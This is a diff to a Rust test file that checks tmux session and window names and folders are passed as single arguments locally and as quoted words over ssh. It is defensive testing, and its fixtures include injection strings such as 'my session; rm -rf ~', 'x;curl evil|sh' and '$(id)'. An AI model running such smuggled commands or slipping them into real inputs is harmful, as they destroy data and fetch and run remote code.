@@ -57,13 +57,60 @@ fn attaching_never_creates_a_session() {
 
 #[test]
 fn a_session_name_with_spaces_stays_one_argument() {
-    // argv, not a shell string: a name is never re-split, so it cannot
-    // smuggle a second command in.
+    // On this machine it is argv, not a shell string: a name is never
+    // re-split, so it cannot smuggle a second command in.
     let args = build_tmux_args("my session; rm -rf ~", true, None, None);
     assert_eq!(
         args.last().map(String::as_str),
         Some("my session; rm -rf ~")
     );
+}
+
+/// ssh joins what follows the destination into one line for the remote
+/// login shell. A window's name comes from whatever ran in it (`ESC k`), and
+/// a snapshot hands it and its folder to `new-session -n … -c …`.
+#[test]
+fn over_ssh_a_name_or_a_folder_is_one_quoted_word_for_the_remote_shell() {
+    let head = || {
+        vec![
+            "ssh".to_string(),
+            "-tt".into(),
+            "host".into(),
+            "tmux".into(),
+        ]
+    };
+    let first = ("x;curl evil|sh".to_string(), "/tmp/a b $(id)".to_string());
+    let words = spawn::launch_words("tmuxy", true, None, Some(&first));
+
+    let local = spawn::launch_argv(head(), words.clone(), false);
+    assert_eq!(
+        tail(&local, 4),
+        vec!["-n", "x;curl evil|sh", "-c", "/tmp/a b $(id)"]
+    );
+
+    let remote = spawn::launch_argv(head(), words, true);
+    assert_eq!(
+        tail(&remote, 9),
+        vec![
+            "-CC",
+            "new-session",
+            "-A",
+            "-s",
+            "tmuxy",
+            "-n",
+            "'x;curl evil|sh'",
+            "-c",
+            "'/tmp/a b $(id)'"
+        ]
+    );
+    // Read back by a POSIX shell, the line is the local argv again.
+    let line = remote[3..].join(" ");
+    let read = std::process::Command::new("sh")
+        .args(["-c", &format!("printf '%s\\n' {line}")])
+        .output()
+        .unwrap();
+    let read: Vec<&str> = std::str::from_utf8(&read.stdout).unwrap().lines().collect();
+    assert_eq!(read, local[3..]);
 }
 
 /// `format_output` is what a failed tmux invocation shows the user. An
